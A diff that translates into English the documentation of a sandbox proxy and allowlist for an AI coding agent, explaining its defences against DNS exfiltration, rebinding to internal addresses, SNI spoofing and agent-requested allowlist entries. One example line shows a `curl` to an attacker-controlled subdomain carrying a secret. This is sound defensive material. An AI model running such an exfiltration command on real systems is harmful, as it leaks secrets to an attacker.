@@ -1,65 +1,139 @@
-# Proxy und Allowlist
+# Proxy and allowlist
 
-Programme in der Sandbox erreichen das Netz nur über den Squid-Proxy, und dort nur, was auf einer Allowlist steht. Wie man Hosts freigibt, steht unter [Hosts freigeben](../guides/allowlist.md).
+Programs in the sandbox reach the network only through the Squid proxy, and there only what is on an allowlist.
+How to allow hosts is described under [Allowing hosts](../guides/allowlist.md).
 
-## Was der Proxy durchlässt
+## What the proxy lets through
 
-`curl`, `pip` und Co. landen im Shell-Tool am Proxy. Was nicht auf der Liste steht, wird mit 403 abgewiesen, und `ocbox blocked` zeigt, was gefehlt hat.
+In the shell tool, `curl`, `pip` and the like end up at the proxy.
+What is not on the list is denied with 403, and `ocbox blocked` shows what was missing.
 
-Ports: Ein Eintrag ohne Port (`repo.example.internal`) gilt nur für 80 und 443 (`Safe_ports` in `proxy/squid.conf`). Jeder andere Port muss ausdrücklich in der Allowlist stehen: Ein Eintrag mit Port (`repo.example.internal:8443`, per `ocbox allow` oder in `proxy/allowlist.d/`) gibt den Host nur auf genau diesem Port frei. `ocbox blocked` zeigt deshalb Host und Port.
+Ports: an entry without a port (`repo.example.internal`) applies only to 80 and 443 (`Safe_ports` in `proxy/squid.conf`).
+Any other port must be in the allowlist explicitly: an entry with a port (`repo.example.internal:8443`, with `ocbox allow` or in `proxy/allowlist.d/`) allows the host only on exactly this port.
+That is why `ocbox blocked` shows host and port.
 
-Die Allowlist vergleicht Namen ohne DNS-Abfrage (`dstdomain -n`): Eine URL mit IP-Adresse (`https://203.0.113.5/`) passt nur auf einen IP-Eintrag. Ohne `-n` schlägt Squid den Reverse-DNS-Eintrag der Adresse nach und vergleicht den mit der Liste, und wer den Reverse-DNS einer Adresse kontrolliert, könnte sie `pypi.org` nennen. Umgekehrt löst der Proxy nur Namen auf, die er auch durchlässt: Die Regeln für IP-Einträge (`dst`) greifen nur bei URLs, die eine IP-Adresse enthalten (ACL `ip_literal`). Sonst bräuchte Squid für jeden abgewiesenen Namen dessen Adresse, und schon `curl http://<geheimnis>.angreifer.example/` hätte das Geheimnis an den DNS-Server des Angreifers geschickt, trotz 403.
+The allowlist compares names without a DNS query (`dstdomain -n`): a URL with an IP address (`https://203.0.113.5/`) matches only an IP entry.
+Without `-n`, Squid looks up the reverse DNS entry of the address and compares that with the list, and whoever controls the reverse DNS of an address could call it `pypi.org`.
+Conversely, the proxy resolves only names that it also lets through: the rules for IP entries (`dst`) apply only to URLs that contain an IP address (ACL `ip_literal`).
+Otherwise Squid would need the address of every denied name, and a mere `curl http://<secret>.attacker.example/` would have sent the secret to the attacker's DNS server, despite the 403.
 
-Programme, die den Proxy ignorieren, kommen gar nicht raus, denn das Netz der Session hat keine Route nach außen und keine externe DNS-Auflösung.
+Programs that ignore the proxy do not get out at all, because the network of the session has no route to the outside and no external DNS resolution.
 
-Java ignoriert `HTTPS_PROXY`. Deshalb sind Proxy und CA direkt in `net.properties`, die Maven-`settings.xml` und den JDK-Truststore eingebaut.
+Java ignores `HTTPS_PROXY`.
+The proxy and the CA are therefore built directly into `net.properties`, the Maven `settings.xml` and the JDK truststore.
 
-<a id="ziele-des-proxys"></a>
+## Where the proxy never connects
 
-## Wohin der Proxy nie verbindet
+A name on the list says nothing about where it points.
+Whoever controls the DNS of an allowed name could make it point to the dev server of another session (the proxy is attached to every session network), to a service of the computer (it is the gateway of `ocbox-egress`) or to the metadata endpoint of a cloud VM.
+The proxy therefore never connects to loopback addresses, link-local addresses and addresses from the networks it is attached to itself, not even if such an address is on the list itself (ACL `blocked_dst`).
+`reload-allowlist` rewrites the networks from the container's routes at every load, and `ocbox` attaches the proxy to the network of a session before it has it load.
+If a name has several addresses, one of them is enough for the denial.
 
-Ein Name auf der Liste sagt nichts darüber, wohin er zeigt. Wer das DNS eines freigegebenen Namens bestimmt, könnte ihn auf den Dev-Server einer anderen Session zeigen lassen (der Proxy hängt in jedem Session-Netz), auf einen Dienst des Rechners (er ist das Gateway von `ocbox-egress`) oder auf den Metadata-Endpoint einer Cloud-VM. Der Proxy verbindet sich deshalb nie mit Loopback-Adressen, Link-Local-Adressen und Adressen aus den Netzen, an denen er selbst hängt, auch nicht, wenn so eine Adresse selbst auf der Liste steht (ACL `blocked_dst`). `reload-allowlist` schreibt die Netze bei jedem Laden aus den Routen des Containers neu, und `ocbox` hängt den Proxy an das Netz einer Session, bevor es laden lässt. Hat ein Name mehrere Adressen, genügt eine davon für die Ablehnung.
+- **When it checks:** Where Squid would resolve the name anyway, so never for a name that is not on the list.
+    For HTTP in the rule that lets the name through (answer 403).
+    For `CONNECT` only in the `splice` rule, after the name in the TLS handshake has matched, too (the connection ends in the handshake).
+    This keeps the check of `ocbox doctor` free of DNS: it asks for an allowed name that does not exist.
+- **The address checked is the one used:** Squid keeps a DNS answer in the cache for at least one minute (`negative_dns_ttl`), even if the answer itself names a lifetime of 0.
+    The connection therefore goes to the address that was checked, and a DNS server that names another one the second time gains nothing (reproduced, see [What is tested](../development/tested.md)).
+- **What remains:** An allowed name still reaches other private addresses (`10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16` outside the Docker networks).
+    That is how internal hosts such as a repository manager are named.
+    So a name whose DNS an attacker controls can point to a device in the local network or to the computer's address in this network, on the allowed ports.
+    What helps against this is allowing only hosts that you know.
 
-- **Wann geprüft wird:** Dort, wo Squid den Namen ohnehin auflösen würde, also nie für einen Namen, der nicht auf der Liste steht. Bei HTTP in der Regel, die den Namen durchlässt (Antwort 403). Bei `CONNECT` erst in der `splice`-Regel, nachdem auch der Name im TLS-Handshake gepasst hat (die Verbindung endet im Handshake). Das hält die Prüfung von `ocbox doctor` frei von DNS: Sie fragt nach einem freigegebenen Namen, den es nicht gibt.
-- **Geprüfte Adresse ist die benutzte:** Squid hält eine DNS-Antwort mindestens eine Minute im Cache (`negative_dns_ttl`), auch wenn sie selbst eine Lebensdauer von 0 nennt. Die Verbindung geht deshalb an die Adresse, die geprüft wurde, und ein DNS-Server, der beim zweiten Mal eine andere nennt, gewinnt nichts (nachgestellt, siehe [Was getestet ist](../development/tested.md)).
-- **Was bleibt:** Andere private Adressen (`10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16` außerhalb der Docker-Netze) erreicht ein freigegebener Name weiter. So heißen interne Hosts wie ein Repository-Manager. Ein Name, dessen DNS ein Angreifer bestimmt, kann also auf ein Gerät im lokalen Netz zeigen oder auf die Adresse des Rechners in diesem Netz, auf den freigegebenen Ports. Dagegen hilft, nur Hosts freizugeben, die man kennt.
+## The computer itself
 
-<a id="rechner-nur-ueber-forward"></a>
+Containers know the computer that Docker runs on under special names, above all `host.docker.internal`.
+With Docker Desktop, the name points to an address in the network of the Docker VM, and what connects there arrives at `localhost` of the computer, even at services that listen only there.
+For the proxy, this is a second loopback.
+So only [`ocbox forward`](ports.md) leads to `localhost` of the computer, per project and per port, and never the allowlist:
 
-## Der Rechner selbst
+- The proxy denies the names under `.docker.internal`, `.containers.internal`, `.lima.internal` and `.rancher-desktop.internal`, whatever is on the lists (ACL `this_computer`), without resolving them.
+    `ocbox allow` does not accept them and names `ocbox forward`.
+- The addresses behind these names are in `blocked_dst`, for another allowed name that points there.
+    `reload-allowlist` asks for them once per start of the proxy container.
+    Docker answers its own names itself.
+    If it does not know them (Docker directly on the computer, without a VM), the question goes to the DNS server, the answer is "does not exist", and nothing is added.
 
-Container kennen den Rechner, auf dem Docker läuft, unter eigenen Namen, vor allem `host.docker.internal`. Mit Docker Desktop zeigt der Name auf eine Adresse im Netz der Docker-VM, und was sich dorthin verbindet, kommt bei `localhost` des Rechners an, auch bei Diensten, die nur dort lauschen. Für den Proxy ist das ein zweites Loopback. Zu `localhost` des Rechners führt deshalb nur [`ocbox forward`](ports.md), pro Projekt und pro Port, und nie die Allowlist:
+A service of the computer that listens in the network (on `0.0.0.0` or the address in the LAN) is, for the proxy, a host of the local network like any other and can be allowed by this address.
 
-- Der Proxy lehnt die Namen unter `.docker.internal`, `.containers.internal`, `.lima.internal` und `.rancher-desktop.internal` ab, was immer auf den Listen steht (ACL `this_computer`), ohne sie aufzulösen. `ocbox allow` nimmt sie nicht an und nennt `ocbox forward`.
-- Die Adressen hinter diesen Namen stehen in `blocked_dst`, für einen anderen freigegebenen Namen, der dorthin zeigt. `reload-allowlist` fragt sie einmal pro Start des Proxy-Containers ab. Docker beantwortet seine eigenen Namen selbst. Kennt es sie nicht (Docker direkt auf dem Rechner, ohne VM), geht die Frage an den DNS-Server, die Antwort ist „gibt es nicht“ und nichts kommt dazu.
+## Name in the TLS handshake
 
-Ein Dienst des Rechners, der im Netz lauscht (auf `0.0.0.0` oder der Adresse im LAN), ist für den Proxy ein Host des lokalen Netzes wie jeder andere und über diese Adresse freigebbar.
+The host in the `CONNECT` is only what the client tells the proxy.
+In the tunnel, it could ask the server for another name in the TLS handshake (SNI), and a server that serves many names under one address (a CDN) then answers as this other one.
+For every `CONNECT`, the proxy therefore reads the name from the handshake (`ssl_bump peek`) and passes the connection through unchanged (`splice`) only if this name is allowed for the session on this port, too.
+Otherwise it ends the connection before the server sees anything of it.
+Nothing is decrypted: the proxy issues no certificates, no additional CA is needed in the sandbox, and the client still checks the real certificate of the server.
+In detail:
 
-<a id="tls-name"></a>
+- A handshake without a name is ended.
+    Otherwise the server could choose the website by the `Host` header of the encrypted request.
+    Today's clients always give a name, only very old ones are affected.
+    A small helper program (`proxy/tls-name.sh`) tells Squid whether there is a name: the ACL for the name itself silently takes the host of the `CONNECT` if there is none.
+- With a `CONNECT` to an allowed IP address, every name gets through, and also a handshake without a name: the entry names the address, and clients give no name for an address.
+- The name must be on the list, but it need not be the same as in the `CONNECT`.
+- A tunnel that does not begin with a TLS handshake is ended.
+    So only TLS runs over `CONNECT`, no SSH and no plain HTTP (that goes through the proxy without `CONNECT`).
+- In these cases, the client sees a broken-off TLS handshake, not a 403: the proxy has already agreed to the `CONNECT` before it knows the name.
+    `ocbox blocked` shows the denied name like a denied host.
+    An allowed host that cannot be reached looks the same.
+- To read the handshake, Squid needs a certificate on the port, and without one it would pass every tunnel through unchecked.
+    The proxy container creates its own at the start, and it never goes to a client.
+- `ocbox doctor` shows in the line `TLS name check of the proxy:` whether the check works on the running proxy.
+    A proxy without it (a Squid without OpenSSL, a missing certificate) answers all other checks correctly.
+    For the duration of the check, `ocbox doctor` therefore gives its own session an allowlist entry with a name that does not exist (`allowed-<pid>.ocbox-doctor.invalid`) and asks from the sandbox for a tunnel there with another name in the handshake.
+    A proxy that checks ends the connection without looking for the host and writes this to the log (`terminate` and the name).
+    `ocbox doctor` reads this line.
+    If the check is missing, it ends with an error.
 
-## Name im TLS-Handshake
+## Allowlist per project
 
-Der Host im `CONNECT` ist nur das, was der Client dem Proxy nennt. Im Tunnel könnte er den Server beim TLS-Handshake nach einem anderen Namen fragen (SNI), und ein Server, der viele Namen unter einer Adresse bedient (ein CDN), antwortet dann als dieser andere. Der Proxy liest deshalb bei jedem `CONNECT` den Namen aus dem Handshake (`ssl_bump peek`) und reicht die Verbindung nur unverändert durch (`splice`), wenn auch dieser Name für die Session auf diesem Port freigegeben ist. Sonst beendet er die Verbindung, bevor der Server etwas davon sieht. Entschlüsselt wird dabei nichts: Der Proxy stellt keine Zertifikate aus, in der Sandbox ist keine zusätzliche CA nötig, und der Client prüft weiter das echte Zertifikat des Servers. Im Einzelnen:
+Besides the global allowlist (proxy image plus `~/.config/opencode-sandbox/allowlist.d/*.txt`), every project has its own list: `allowlist.d/projects/<project>-<hash>.txt` in the config folder, the same key as for the home.
+It applies only to sessions of this project.
 
-- Ein Handshake ohne Namen wird beendet. Der Server könnte die Website sonst nach dem `Host`-Header der verschlüsselten Anfrage auswählen. Heutige Clients nennen immer einen Namen, betroffen sind nur sehr alte. Ob ein Name da ist, sagt Squid ein kleines Hilfsprogramm (`proxy/tls-name.sh`): Die ACL für den Namen selbst nimmt ohne Namen stillschweigend den Host des `CONNECT`.
-- Bei einem `CONNECT` auf eine freigegebene IP-Adresse kommt jeder Name durch und auch ein Handshake ohne Namen: Der Eintrag benennt die Adresse, und für eine Adresse nennen Clients keinen Namen.
-- Der Name muss auf der Liste stehen, aber nicht derselbe sein wie im `CONNECT`.
-- Ein Tunnel, der nicht mit einem TLS-Handshake beginnt, wird beendet. Über `CONNECT` läuft also nur TLS, kein SSH und kein HTTP im Klartext (das geht ohne `CONNECT` über den Proxy).
-- Der Client sieht in diesen Fällen einen abgebrochenen TLS-Handshake, kein 403: Der Proxy hat dem `CONNECT` schon zugestimmt, bevor er den Namen kennt. `ocbox blocked` zeigt den abgewiesenen Namen wie einen abgewiesenen Host. Dasselbe Bild gibt ein freigegebener Host, der nicht erreichbar ist.
-- Squid braucht für das Mitlesen ein Zertifikat am Port und würde ohne es jeden Tunnel ungeprüft durchreichen. Der Proxy-Container erzeugt beim Start ein eigenes, das nie an einen Client geht.
-- Ob die Prüfung am laufenden Proxy wirkt, zeigt `ocbox doctor` in der Zeile `TLS name check of the proxy:`. Ein Proxy ohne sie (ein Squid ohne OpenSSL, ein fehlendes Zertifikat) beantwortet alle anderen Prüfungen richtig. `ocbox doctor` gibt deshalb seiner eigenen Session für die Dauer der Prüfung einen Allowlist-Eintrag mit einem Namen, den es nicht gibt (`allowed-<pid>.ocbox-doctor.invalid`), und fragt aus der Sandbox nach einem Tunnel dorthin mit einem anderen Namen im Handshake. Ein Proxy, der prüft, beendet die Verbindung, ohne nach dem Host zu suchen, und schreibt das ins Log (`terminate` und der Name). Diese Zeile liest `ocbox doctor`. Fehlt die Prüfung, endet es mit einem Fehler.
-
-## Allowlist pro Projekt
-
-Neben der globalen Allowlist (Proxy-Image plus `~/.config/opencode-sandbox/allowlist.d/*.txt`) hat jedes Projekt eine eigene Liste: `allowlist.d/projects/<projekt>-<hash>.txt` im Config-Ordner, derselbe Schlüssel wie beim Home. Sie gilt nur für Sessions dieses Projekts.
-
-- **Zuordnung:** Der Proxy hängt in jedem Session-Netz, und jedes Netz hat ein eigenes Subnetz. Beim Start schreibt `ocbox` die Zeile `<subnetz> <projekt> <adressen>` nach `~/.local/share/opencode-sandbox/run/sessions/<container>.txt` (read-only im Proxy unter `/etc/squid/sessions`). `reload-allowlist` macht daraus pro Session eine `src`-ACL, die nur zusammen mit den Hosts des Projekts erlaubt. Am Ende der Session entfernt `ocbox` die Datei wieder, Reste beendeter Sessions räumt das nächste `ocbox` weg. Die Adressen sind die von Proxy, Fetcher und LLM-Gateway in diesem Netz. Sie sind nicht die Sandbox: Eine Anfrage von dort weist der Proxy ab, auch für Hosts der globalen Allowlist. Die Listen gelten so nur für die Sandbox, nicht für die Container neben ihr. Findet `ocbox` für einen dieser Container keine Adresse, startet die Session nicht. Startet einer der drei neu, während Sessions laufen, trägt `ocbox` die neuen Adressen nach. Squid wird beim Start jeder Session neu geladen. Scheitert das, startet die Session nicht, und `ocbox` entfernt ihre Datei wieder: Ein Proxy, der die Datei nicht geladen hat, kennt weder das Projekt der Session noch die Adressen, die er in ihrem Netz nicht bedienen darf.
-- **Einträge, die mehr öffnen als einen Host:** `ocbox` sieht sich jeden Eintrag an, bevor er in eine Liste kommt (`EntryRisk`).
-    - Nie angenommen wird, wohin der Proxy ohnehin nicht verbindet: `localhost`, Loopback- und Link-Local-Adressen, die Container von `ocbox` selbst (`ocbox-fetch:8000`) und der Rechner unter seinen Namen in Containern (`host.docker.internal`, siehe [Der Rechner selbst](#rechner-nur-ueber-forward)). Der Eintrag sähe freigegeben aus und täte nichts. Für einen Port des Rechners gibt es `ocbox forward`, die Meldung nennt es.
-    - Erst nach einer eigenen Frage nimmt `ocbox allow` an, was mehr öffnet, als es aussieht: eine ganze Top-Level-Domain (`.com`), ein Netz größer als /16 und einen Namen ohne Punkt (ein Host im lokalen Netz oder ein Container neben dem Proxy). Die Frage nennt, was der Eintrag öffnet. Ohne Terminal wird er nicht eingetragen. Der Grund: Die Bitte um `ocbox allow` kommt oft vom Agenten.
-    - Aus einer Datei des Projekts (`.sandbox/allowlist.txt`, auch über den Entwurf) übernimmt `ocbox` solche Einträge nie. Es nennt sie beim Start mit dem Grund. Zwischen zehn Registries wären sie eine Zeile in einer Ja/Nein-Frage.
-    - Was nur aus Ziffern und Punkten besteht, muss eine IPv4-Adresse oder ein IPv4-Netz sein. Squid beendet sich an einer Zeile wie `10.0.0.0/99` selbst, für alle Sessions (nachgestellt mit Squid 6.14). `reload-allowlist` lässt solche Zeilen deshalb auch aus von Hand geänderten Listen weg und prüft die Konfiguration mit `squid -k parse`, bevor der laufende Squid sie lädt. Scheitert das, behält Squid, was er hat, und `ocbox` meldet den Fehler.
-    - Eine Top-Level-Domain erkennt `ocbox` nur an einem einzelnen Label. `.co.uk` gilt als gewöhnlicher Eintrag.
-- **Was `ocbox` zu einer Freigabe sagen kann:** Die Bitte um `ocbox allow <host>` kommt oft vom Agenten, und wer sie ausführt, kann den Namen selten beurteilen. `ocbox` löst den Namen nicht auf und bewertet ihn nicht. Es sagt das eine, was es weiß: wie oft der Proxy in den letzten 2 Stunden abgewiesen hat, was der Eintrag öffnet (`blocked in the last 2h (14)`), gezählt für das Projekt und mit `-g` für alle. `not blocked in the last 2h: no session asked for it` heißt, dass in dieser Zeit keine Session nach dem Namen gefragt hat. Ohne laufenden Proxy fehlt die Zeile, bei der Auswahl aus der Liste (`ocbox allow` ohne Host) auch: Dort stehen nur abgewiesene Hosts.
-- **Alter einer Freigabe:** Eine Freigabe läuft nicht ab. `ocbox allow` schreibt hinter jeden Eintrag den Tag (`# added 2026-12-10`), und `ocbox allowlist` zeigt ihn hinter den eigenen Einträgen. Die Liste im Proxy-Image und von Hand geschriebene Zeilen haben keinen. Wann ein Eintrag zuletzt gebraucht wurde, zeigt `ocbox` nicht: Das Log des Proxys reicht nur bis zu seinem letzten Start zurück und ist auf 30 MB begrenzt.
-- **Anfrage aus dem Projekt:** `.sandbox/allowlist.txt` im Repo gilt nie direkt, denn der Agent kann den Projektordner beschreiben. `ocbox` zeigt beim Start die Hosts daraus, die noch fehlen, und trägt sie erst nach einem „y“ im Terminal in die Liste auf dem Host ein. Steht beim selben Start die Freigabe eines Projekt-Images an, zeigt `ocbox` beides zusammen und fragt einmal (`y` für beides, `i` nur für das Image), damit aus zwei Fragen hintereinander keine Gewohnheit wird. Jede Fassung der Datei wird einmal gefragt, auch nach einem „Nein“ (Merker in `~/.local/share/opencode-sandbox/project-allowlist/`). Ohne Terminal wird nichts eingetragen. In der Session ist `.sandbox/` read-only gemountet. Die KI schlägt Hosts in `.sandbox/draft/allowlist.txt` vor, `ocbox project apply` zeigt sie im Diff, und das eine „y“ dort trägt sie auch ein. Es gilt nur für die Hosts aus dem Entwurf, die die Frage nennt. Was schon in `.sandbox/allowlist.txt` steht und beim Start abgelehnt wurde, bleibt abgelehnt.
+- **Assignment:** The proxy is attached to every session network, and every network has its own subnet.
+    At the start, `ocbox` writes the line `<subnet> <project> <addresses>` to `~/.local/share/opencode-sandbox/run/sessions/<container>.txt` (read-only in the proxy under `/etc/squid/sessions`).
+    From this, `reload-allowlist` makes a `src` ACL per session that allows only together with the hosts of the project.
+    At the end of the session, `ocbox` removes the file, and the next `ocbox` clears away remains of ended sessions.
+    The addresses are those of the proxy, the fetcher and the LLM gateway in this network.
+    They are not the sandbox: the proxy denies a request from there, even for hosts on the global allowlist.
+    So the lists apply only to the sandbox, not to the containers next to it.
+    If `ocbox` finds no address for one of these containers, the session does not start.
+    If one of the three restarts while sessions are running, `ocbox` enters the new addresses.
+    Squid is reloaded at the start of every session.
+    If that fails, the session does not start, and `ocbox` removes its file again: a proxy that has not loaded the file knows neither the project of the session nor the addresses that it must not serve in its network.
+- **Entries that open more than one host:** `ocbox` looks at every entry before it gets onto a list (`EntryRisk`).
+    - Never accepted is a place where the proxy does not connect anyway: `localhost`, loopback and link-local addresses, the containers of `ocbox` itself (`ocbox-fetch:8000`) and the computer under its names in containers (`host.docker.internal`, see [The computer itself](#the-computer-itself)).
+        The entry would look allowed and do nothing.
+        For a port of your computer there is `ocbox forward`, and the message names it.
+    - Only after an extra question does `ocbox allow` accept what opens more than it seems to: a whole top-level domain (`.com`), a network larger than /16 and a name without a dot (a host in the local network or a container next to the proxy).
+        The question names what the entry opens.
+        Without a terminal it is not entered.
+        The reason: the request for `ocbox allow` often comes from the agent.
+    - From a file of the project (`.sandbox/allowlist.txt`, also through the draft), `ocbox` never accepts such entries.
+        It names them at the start with the reason.
+        Among ten registries, they would be just one line in a yes/no question.
+    - What consists only of digits and dots must be an IPv4 address or an IPv4 network.
+        Squid shuts itself down on a line such as `10.0.0.0/99`, for all sessions (reproduced with Squid 6.14).
+        `reload-allowlist` therefore also leaves such lines out of lists changed by hand and checks the configuration with `squid -k parse` before the running Squid loads it.
+        If that fails, Squid keeps what it has, and `ocbox` reports the error.
+    - `ocbox` recognizes a top-level domain only by a single label.
+        `.co.uk` counts as an ordinary entry.
+- **What `ocbox` can say about an entry:** The request for `ocbox allow <host>` often comes from the agent, and whoever runs it can rarely judge the name.
+    `ocbox` does not resolve the name and does not rate it.
+    It says the one thing it knows: how often in the last 2 hours the proxy has denied what the entry opens (`blocked in the last 2h (14)`), counted for the project and with `-g` for all.
+    `not blocked in the last 2h: no session asked for it` means that no session has asked for the name in that time.
+    Without a running proxy the line is missing, and also when you choose from the list (`ocbox allow` without a host): only denied hosts are there.
+- **Age of an entry:** An allowed host does not expire.
+    `ocbox allow` writes the day next to every entry (`# added 2026-12-10`), and `ocbox allowlist` shows it next to your own entries.
+    The list in the proxy image and lines written by hand have none.
+    `ocbox` does not show when an entry was last used: the proxy's log reaches back only to its last start and is limited to 30 MB.
+- **Request from the project:** `.sandbox/allowlist.txt` in the repo never applies directly, because the agent can write to the project folder.
+    At the start, `ocbox` shows the hosts from it that are still missing and enters them into the list on the host only after a "y" in the terminal.
+    If the same start asks for the approval of a project image, `ocbox` shows both together and asks once (`y` for both, `i` only for the image), so that two questions in a row do not become a habit.
+    Every version of the file is asked about once, even after a "no" (remembered in `~/.local/share/opencode-sandbox/project-allowlist/`).
+    Without a terminal nothing is entered.
+    In the session, `.sandbox/` is mounted read-only.
+    The AI suggests hosts in `.sandbox/draft/allowlist.txt`, `ocbox project apply` shows them in the diff, and the one "y" there enters them, too.
+    It applies only to the hosts from the draft that the question names.
+    What is already in `.sandbox/allowlist.txt` and was declined at the start stays declined.
